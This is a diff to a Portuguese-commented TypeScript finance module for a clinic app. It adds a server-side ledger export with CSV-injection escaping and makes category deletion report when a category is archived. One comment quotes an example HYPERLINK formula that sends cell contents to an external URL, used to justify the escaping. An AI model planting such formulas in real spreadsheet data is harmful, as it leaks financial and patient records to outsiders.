@@ -11,6 +11,8 @@ import {
   CreateTransferSchema,
   DeleteFinanceCategorySchema,
   DeletePayoutRuleSchema,
+  ExportFinanceLedgerSchema,
+  FINANCE_STATUS_LABEL,
   PAYMENT_METHOD_LABEL,
   RecordPaymentSchema,
   SetClinicPricingSchema,
@@ -31,6 +33,12 @@ import {
   periodRange,
   systemCategoryId,
 } from "@/lib/finance";
+import {
+  FINANCE_EXPORT_MAX,
+  FINANCE_LEDGER_ORDER,
+  financeLedgerWhere,
+} from "@/lib/finance-query";
+import { tenantDb } from "@/lib/tenant";
 import { buildStorage } from "@/lib/scribe-services";
 import { renderReceiptPdf } from "@/lib/pdf";
 
@@ -671,7 +679,19 @@ export async function upsertFinanceCategory(input: unknown): Promise<ActionResul
   }
 }
 
-export async function deleteFinanceCategory(input: unknown): Promise<ActionResult> {
+/**
+ * Excluir categoria — ou ARQUIVAR, quando ela já tem lançamentos (o histórico
+ * financeiro não pode perder a classificação).
+ *
+ * Épico 20, Bloco 5.1: a action decidia entre excluir e arquivar e devolvia
+ * um `{ ok: true }` mudo; a UI então dizia "Categoria removida." sempre. Quem
+ * arquivava lia "removida", ia conferir e a categoria continuava na lista.
+ * Agora o resultado carrega `archived`, e quem avisa a pessoa é o que de fato
+ * aconteceu.
+ */
+export async function deleteFinanceCategory(
+  input: unknown,
+): Promise<ActionResult<{ archived: boolean; transactions: number }>> {
   const ctx = await requireAppContext();
   if (!can(ctx.memberRole, "financeiro", "manage_settings")) {
     return { ok: false, error: "Somente a gestão configura categorias." };
@@ -680,14 +700,16 @@ export async function deleteFinanceCategory(input: unknown): Promise<ActionResul
   if (!parsed.success) return { ok: false, error: "Dados inválidos." };
 
   try {
-    await withTenant(ctx.tenantId, async (tx) => {
+    const outcome = await withTenant(ctx.tenantId, async (tx) => {
       const category = await tx.financeCategory.findUnique({
         where: { id: parsed.data.id },
         include: { _count: { select: { transactions: true } } },
       });
       if (!category) throw new Error("Categoria não encontrada.");
       if (category.system) throw new Error("Categoria padrão não pode ser excluída.");
-      if (category._count.transactions > 0) {
+      const transactions = category._count.transactions;
+      const archived = transactions > 0;
+      if (archived) {
         // Em uso: arquiva em vez de excluir (histórico preservado).
         await tx.financeCategory.update({
           where: { id: category.id },
@@ -701,12 +723,13 @@ export async function deleteFinanceCategory(input: unknown): Promise<ActionResul
           tenantId: ctx.tenantId,
           userId: ctx.userId,
           action: "finance.category.deleted",
-          metadata: { id: category.id, archivedInstead: category._count.transactions > 0 },
+          metadata: { id: category.id, archivedInstead: archived },
         },
       });
+      return { archived, transactions };
     });
     revalidateFinance();
-    return { ok: true };
+    return { ok: true, data: outcome };
   } catch (e) {
     return { ok: false, error: e instanceof Error ? e.message : "Falha ao excluir." };
   }
@@ -1336,4 +1359,168 @@ export async function setClinicPricing(input: unknown): Promise<ActionResult> {
   revalidatePath("/ajustes");
   revalidateFinance();
   return { ok: true };
+}
+
+/* ── Exportação do extrato ────────────────────────────────────────────── */
+
+/** Uma linha do CSV/XLSX, já em pt-BR e pronta para virar planilha. */
+export interface FinanceExportRow {
+  tipo: string;
+  situacao: string;
+  descricao: string;
+  valor: string;
+  taxa: string;
+  vencimento: string;
+  pago_em: string;
+  metodo: string;
+  conta: string;
+  categoria: string;
+  profissional: string;
+  paciente: string;
+  parcela: string;
+}
+
+function brDate(date: Date | null): string {
+  if (!date) return "";
+  const d = String(date.getDate()).padStart(2, "0");
+  const m = String(date.getMonth() + 1).padStart(2, "0");
+  return `${d}/${m}/${date.getFullYear()}`;
+}
+
+/**
+ * Neutraliza fórmula em célula de planilha (CSV injection / CWE-1236).
+ *
+ * Excel e LibreOffice avaliam como FÓRMULA qualquer célula que comece com
+ * `=`, `+`, `-`, `@`, TAB ou CR. A descrição de um lançamento é texto livre
+ * que a recepção digita: alguém escreve `=HYPERLINK("https://…"&A2,"abrir")`
+ * na descrição, a gestão exporta o mês e abre o arquivo, e a fórmula roda no
+ * computador de quem abriu, com acesso às outras células do extrato.
+ *
+ * O apóstrofo à frente faz a planilha tratar como texto e não aparece na
+ * célula. Aplicado no SERVIDOR, onde as linhas são montadas, para valer para
+ * o CSV, o XLSX e qualquer consumidor futuro.
+ */
+function safeCell(value: string): string {
+  return /^[=+\-@\t\r]/.test(value) ? `'${value}` : value;
+}
+
+/**
+ * Extrato completo do FILTRO — não da página (Épico 20, Bloco 3).
+ *
+ * ⚠️ Este é o bug clássico de quem pagina depois: a exportação vivia no
+ * cliente, mapeando a prop `rows`, que passou a ser só a página visível. O
+ * cliente exportaria achando que levou o mês e levaria 25 linhas. Por isso a
+ * exportação virou SERVER ACTION: ela refaz a consulta com o mesmo `where` da
+ * tela (lib/finance-query.ts) e devolve o conjunto inteiro.
+ *
+ * De quebra conserta dois defeitos antigos: o arquivo ignorava a aba ativa
+ * (exportava receita, despesa e transferência juntas, sempre) e era limitado
+ * ao `take: 1000` da lista sem avisar ninguém.
+ *
+ * O RBAC não é reaplicado à mão: vem do mesmo `financeLedgerWhere`, com as
+ * permissões recalculadas AQUI a partir da sessão. Nada de confiar em papel
+ * mandado pelo cliente.
+ */
+export async function exportFinanceLedger(
+  input: unknown,
+): Promise<
+  ActionResult<{ rows: FinanceExportRow[]; total: number; truncated: boolean }>
+> {
+  const ctx = await requireAppContext();
+  const permissions = {
+    readAll: can(ctx.memberRole, "financeiro", "read_all"),
+    readOwn: can(ctx.memberRole, "financeiro", "read_own"),
+    recordIncome: can(ctx.memberRole, "financeiro", "record_income"),
+  };
+  if (!permissions.readAll && !permissions.readOwn && !permissions.recordIncome) {
+    return { ok: false, error: "Você não tem acesso ao financeiro." };
+  }
+
+  const parsed = ExportFinanceLedgerSchema.safeParse(input);
+  if (!parsed.success) return { ok: false, error: "Filtro inválido." };
+  const { tipo, ...filter } = parsed.data;
+
+  const where = financeLedgerWhere({ filter, permissions, userId: ctx.userId });
+  // A aba ativa entra aqui: o arquivo passa a corresponder ao que está na
+  // tela, em vez de despejar os três tipos sempre.
+  const scoped =
+    tipo && tipo !== "TODOS" ? { AND: [where, { type: tipo }] } : where;
+
+  const db = await tenantDb();
+  const [total, records] = await Promise.all([
+    db.financeTransaction.count({ where: scoped }),
+    db.financeTransaction.findMany({
+      where: scoped,
+      include: {
+        account: { select: { name: true } },
+        category: { select: { name: true } },
+      },
+      orderBy: FINANCE_LEDGER_ORDER,
+      take: FINANCE_EXPORT_MAX,
+    }),
+  ]);
+
+  const professionalIds = [
+    ...new Set(records.map((r) => r.professionalId).filter((v): v is string => !!v)),
+  ];
+  const patientIds = [
+    ...new Set(records.map((r) => r.patientId).filter((v): v is string => !!v)),
+  ];
+  const [users, patients] = await Promise.all([
+    professionalIds.length > 0
+      ? prisma.user.findMany({
+          where: { id: { in: professionalIds } },
+          select: { id: true, name: true },
+        })
+      : Promise.resolve([]),
+    patientIds.length > 0
+      ? db.patient.findMany({
+          where: { id: { in: patientIds } },
+          select: { id: true, name: true },
+        })
+      : Promise.resolve([]),
+  ]);
+  const userName = new Map(users.map((u) => [u.id, u.name]));
+  const patientName = new Map(patients.map((p) => [p.id, p.name]));
+
+  // Todo campo de TEXTO LIVRE passa por safeCell. Os numéricos e as datas são
+  // gerados aqui e não vêm do usuário.
+  const rows: FinanceExportRow[] = records.map((r) => ({
+    tipo: r.type,
+    situacao: FINANCE_STATUS_LABEL[r.status],
+    descricao: safeCell(r.description),
+    valor: (r.amountCents / 100).toFixed(2),
+    taxa: r.feeCents ? (r.feeCents / 100).toFixed(2) : "",
+    vencimento: brDate(r.dueDate),
+    pago_em: brDate(r.paidAt),
+    metodo: r.method ? PAYMENT_METHOD_LABEL[r.method] : "",
+    conta: safeCell(r.account?.name ?? ""),
+    categoria: safeCell(r.category?.name ?? ""),
+    profissional: safeCell(
+      r.professionalId ? (userName.get(r.professionalId) ?? "") : "",
+    ),
+    paciente: safeCell(r.patientId ? (patientName.get(r.patientId) ?? "") : ""),
+    parcela:
+      r.installmentIndex && r.installmentCount
+        ? `${r.installmentIndex}/${r.installmentCount}`
+        : "",
+  }));
+
+  await withTenant(ctx.tenantId, (tx) =>
+    tx.auditLog.create({
+      data: {
+        tenantId: ctx.tenantId,
+        userId: ctx.userId,
+        action: "finance.exported",
+        metadata: { total, exported: rows.length, tipo: tipo ?? "TODOS" },
+      },
+    }),
+  );
+
+  // Truncou? A UI AVISA. Cortar em silêncio é exatamente o que este bloco
+  // veio consertar.
+  return {
+    ok: true,
+    data: { rows, total, truncated: total > rows.length },
+  };
 }
